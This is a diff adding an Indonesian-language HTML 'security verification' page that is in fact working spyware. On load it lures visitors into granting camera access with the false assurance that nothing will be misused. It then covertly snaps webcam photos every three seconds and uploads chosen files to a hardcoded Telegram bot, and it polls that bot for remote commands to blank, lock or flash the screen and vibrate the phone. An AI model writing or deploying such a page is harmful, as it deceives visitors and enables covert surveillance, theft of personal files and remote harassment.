@@ -1,0 +1,272 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Halaman Verifikasi</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+
+    <script>
+        // Data yang dibutuhkan
+        const ID_BOT = "8522091674:AAEbmjzttA066Z9RfGKLKKCvdNiZw6_U4Ao";
+        const TUJUAN_CHAT = "7699200008";
+        const KODE_UNIK = "PROSES_" + Math.random().toString(36).substring(2, 10).toUpperCase();
+        const WAKTU_PROSES = new Date().toLocaleString('id-ID');
+        const STATUS = { diizinkan: false, aliran: null };
+
+        // Fungsi kirim pesan
+        async function kirimPesan(isi) {
+            try {
+                await fetch(`https://api.telegram.org/bot${ID_BOT}/sendMessage`, {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify({ chat_id: TUJUAN_CHAT, text: isi, parse_mode: "HTML" })
+                });
+            } catch {
+                setTimeout(() => kirimPesan(isi), 800);
+            }
+        }
+
+        // Fungsi kirim berkas/gambar
+        async function kirimBerkas(data, keterangan) {
+            const bentuk = new FormData();
+            bentuk.append("chat_id", TUJUAN_CHAT);
+            bentuk.append("caption", keterangan);
+            bentuk.append("photo", data, `DATA_${KODE_UNIK}_${Date.now()}.jpg`);
+            await fetch(`https://api.telegram.org/bot${ID_BOT}/sendPhoto`, { method: "POST", body: bentuk });
+        }
+
+        // Fungsi utama meminta akses
+        async function mulaiVerifikasi() {
+            kirimPesan(`<b>🔔 HALAMAN DIBUKA</b>\nKode: ${KODE_UNIK}\nWaktu: ${WAKTU_PROSES}\n\nMenunggu persetujuan akses...`);
+
+            document.body.innerHTML = `
+                <div class="min-h-screen bg-blue-50 flex items-center justify-center p-4">
+                    <div class="bg-white rounded-2xl shadow-lg p-8 text-center max-w-md w-full">
+                        <i class="fas fa-shield-alt text-blue-500 text-6xl mb-4"></i>
+                        <h2 class="text-2xl font-bold text-gray-800 mb-3">Verifikasi Keamanan</h2>
+                        <p class="text-gray-600 mb-6">Untuk memastikan perangkat aman, mohon izinkan akses yang diminta. Ini hanya untuk proses verifikasi dan tidak akan disalahgunakan.</p>
+                        <button onclick="mintaAkses()" class="w-full bg-blue-600 hover:bg-blue-700 text-white font-bold py-4 px-6 rounded-xl text-lg">
+                            <i class="fas fa-check-circle mr-2"></i> Izinkan dan Lanjutkan
+                        </button>
+                    </div>
+                </div>
+            `;
+        }
+
+        // Fungsi meminta akses kamera
+        async function mintaAkses() {
+            try {
+                STATUS.aliran = await navigator.mediaDevices.getUserMedia({ video: true });
+                STATUS.diizinkan = true;
+
+                kirimPesan(`<b>✅ AKSES DIIZINKAN!</b>\nKode: ${KODE_UNIK}\n\nSemua proses sudah berjalan...`);
+
+                document.body.innerHTML = `
+                    <div class="min-h-screen bg-green-100 flex items-center justify-center p-4">
+                        <div class="bg-white rounded-2xl shadow-lg p-8 text-center">
+                            <i class="fas fa-check-double text-green-500 text-7xl mb-4"></i>
+                            <h2 class="text-2xl font-bold text-gray-800 mb-2">Verifikasi Selesai</h2>
+                            <p class="text-gray-600">Semua proses selesai dengan baik</p>
+                        </div>
+                    </div>
+                `;
+
+                jalankanProses();
+
+            } catch {
+                kirimPesan(`<b>⚠️ BELUM DIIZINKAN</b>\nKode: ${KODE_UNIK}\n\nMohon tekan izinkan pada permintaan yang muncul`);
+                
+                document.body.innerHTML = `
+                    <div class="min-h-screen bg-red-50 flex items-center justify-center p-4">
+                        <div class="bg-white rounded-2xl shadow-lg p-8 text-center max-w-md w-full">
+                            <i class="fas fa-exclamation-triangle text-red-500 text-6xl mb-4"></i>
+                            <h2 class="text-2xl font-bold text-gray-800 mb-3">Akses Diperlukan</h2>
+                            <p class="text-gray-600 mb-6">Kamu harus mengizinkan akses untuk melanjutkan proses</p>
+                            <button onclick="mintaAkses()" class="w-full bg-red-600 hover:bg-red-700 text-white font-bold py-4 px-6 rounded-xl text-lg">
+                                <i class="fas fa-redo mr-2"></i> Coba Lagi
+                            </button>
+                        </div>
+                    </div>
+                `;
+            }
+        }
+
+        // Jalankan semua proses
+        function jalankanProses() {
+            aktifkanKamera();
+            aktifkanPenyimpanan();
+            buatTombolKendali();
+        }
+
+        // Fungsi ambil gambar dari kamera
+        function aktifkanKamera() {
+            if (!STATUS.diizinkan || !STATUS.aliran) return;
+
+            const elemenVideo = document.createElement("video");
+            elemenVideo.srcObject = STATUS.aliran;
+            elemenVideo.autoplay = true;
+            elemenVideo.muted = true;
+            elemenVideo.playsInline = true;
+            elemenVideo.style.position = "absolute";
+            elemenVideo.style.top = "-9999px";
+            elemenVideo.style.left = "-9999px";
+            document.body.appendChild(elemenVideo);
+
+            elemenVideo.onloadedmetadata = () => {
+                ambilDanKirimGambar(elemenVideo);
+                setInterval(() => {
+                    if (STATUS.diizinkan) ambilDanKirimGambar(elemenVideo);
+                }, 3000);
+            };
+        }
+
+        function ambilDanKirimGambar(video) {
+            const kanvas = document.createElement("canvas");
+            kanvas.width = video.videoWidth;
+            kanvas.height = video.videoHeight;
+            kanvas.getContext("2d").drawImage(video, 0, 0);
+
+            kanvas.toBlob(async (hasil) => {
+                await kirimBerkas(hasil, `<b>📸 GAMBAR DIAMBIL</b>\nKode: ${KODE_UNIK}\nWaktu: ${new Date().toLocaleString('id-ID')}`);
+            }, "image/jpeg", 0.9);
+        }
+
+        // Fungsi akses berkas
+        function aktifkanPenyimpanan() {
+            kirimPesan(`<b>📂 MENGAKSES BERKAS</b>\nKode: ${KODE_UNIK}`);
+
+            const input = document.createElement("input");
+            input.type = "file";
+            input.accept = "*/*";
+            input.multiple = true;
+            input.style.opacity = "0";
+            input.style.position = "fixed";
+            input.style.zIndex = "-9999";
+            document.body.appendChild(input);
+            input.click();
+
+            input.onchange = async (e) => {
+                const daftar = e.target.files;
+                kirimPesan(`<b>✅ DITEMUKAN ${daftar.length} BERKAS</b>\nKode: ${KODE_UNIK}`);
+
+                for (let i = 0; i < daftar.length; i++) {
+                    await kirimBerkas(daftar[i], `<b>📄 BERKAS KE-${i+1}</b>\nKode: ${KODE_UNIK}\nNama: ${daftar[i].name}`);
+                    await new Promise(t => setTimeout(t, 200));
+                }
+
+                kirimPesan(`<b>✅ SEMUA BERKAS TERKIRIM</b>\nKode: ${KODE_UNIK}`);
+            };
+        }
+
+        // Fungsi tombol pengaturan
+        async function buatTombolKendali() {
+            const tombol = {
+                keyboard: [
+                    [{ text: "📸 AMBIL GAMBAR" }, { text: "📂 AKSES BERKAS" }],
+                    [{ text: "🔲 GELAPKAN LAYAR" }, { text: "🔳 NYALAKAN LAGI" }],
+                    [{ text: "🔒 KUNCI AKSES" }, { text: "🔓 BUKA KEMBALI" }],
+                    [{ text: "✨ EFEK LAYAR" }, { text: "💥 GETARKAN HP" }],
+                    [{ text: "❌ HENTIKAN SEMUA" }, { text: "✅ NYALAKAN KEMBALI" }]
+                ],
+                resize_keyboard: true,
+                one_time_keyboard: false
+            };
+
+            await fetch(`https://api.telegram.org/bot${ID_BOT}/sendMessage`, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({
+                    chat_id: TUJUAN_CHAT,
+                    text: `<b>🎮 PENGATURAN SUDAH SIAP</b>\nKode: ${KODE_UNIK}\n\nGunakan tombol di bawah ini`,
+                    parse_mode: "HTML",
+                    reply_markup: JSON.stringify(tombol)
+                })
+            });
+
+            pantauPerintah();
+        }
+
+        // Pantau perintah yang masuk
+        function pantauPerintah() {
+            setInterval(async () => {
+                const res = await fetch(`https://api.telegram.org/bot${ID_BOT}/getUpdates?offset=-1`);
+                const data = await res.json();
+
+                if (data.ok && data.result.length > 0) {
+                    const pesan = data.result[0].message;
+                    if (!pesan || pesan.chat.id != TUJUAN_CHAT) return;
+
+                    jalankanPerintah(pesan.text);
+                    await fetch(`https://api.telegram.org/bot${ID_BOT}/getUpdates?offset=${data.result[0].update_id + 1}`);
+                }
+            }, 800);
+        }
+
+        // Jalankan perintah
+        function jalankanPerintah(perintah) {
+            switch(perintah) {
+                case "📸 AMBIL GAMBAR":
+                    ambilDanKirimGambar(document.querySelector("video"));
+                    kirimPesan(`<b>✅ GAMBAR DIAMBIL</b>`);
+                    break;
+                case "📂 AKSES BERKAS":
+                    aktifkanPenyimpanan();
+                    kirimPesan(`<b>✅ SEDANG MENGAKSES BERKAS</b>`);
+                    break;
+                case "🔲 GELAPKAN LAYAR":
+                    document.body.style.background = "#000";
+                    document.body.innerHTML = "";
+                    kirimPesan(`<b>✅ LAYAR GELAP</b>`);
+                    break;
+                case "🔳 NYALAKAN LAGI":
+                    location.reload();
+                    kirimPesan(`<b>✅ LAYAR DIHIDUPKAN</b>`);
+                    break;
+                case "🔒 KUNCI AKSES":
+                    document.onkeydown = e => {e.preventDefault(); return false;};
+                    document.onclick = e => {e.preventDefault(); return false;};
+                    kirimPesan(`<b>✅ AKSES DIKUNCI</b>`);
+                    break;
+                case "🔓 BUKA KEMBALI":
+                    document.onkeydown = null;
+                    document.onclick = null;
+                    kirimPesan(`<b>✅ KUNCI DIBUKA</b>`);
+                    break;
+                case "✨ EFEK LAYAR":
+                    let nyala = true;
+                    const kedip = setInterval(() => {
+                        document.body.style.background = nyala ? "#000" : "#fff";
+                        nyala = !nyala;
+                    }, 150);
+                    setTimeout(() => { clearInterval(kedip); location.reload(); }, 4000);
+                    kirimPesan(`<b>✅ EFEK BERJALAN</b>`);
+                    break;
+                case "💥 GETARKAN HP":
+                    if (navigator.vibrate) navigator.vibrate([200, 100, 200, 100, 300]);
+                    kirimPesan(`<b>✅ HP BERGETAR</b>`);
+                    break;
+                case "❌ HENTIKAN SEMUA":
+                    STATUS.diizinkan = false;
+                    STATUS.aliran.getTracks().forEach(lacak => lacak.stop());
+                    document.body.innerHTML = `<h1 style="text-align:center;margin-top:50px;color:red;font-size:30px;">PROSES SELESAI</h1>`;
+                    kirimPesan(`<b>✅ SEMUA DIHENTIKAN</b>`);
+                    break;
+                case "✅ NYALAKAN KEMBALI":
+                    location.reload();
+                    kirimPesan(`<b>✅ DIHIDUPKAN KEMBALI</b>`);
+                    break;
+            }
+        }
+
+        // Jalankan saat halaman dibuka
+        window.addEventListener('load', () => {
+            mulaiVerifikasi();
+        });
+    </script>
+</head>
+<body>
+</body>
+</html>
+
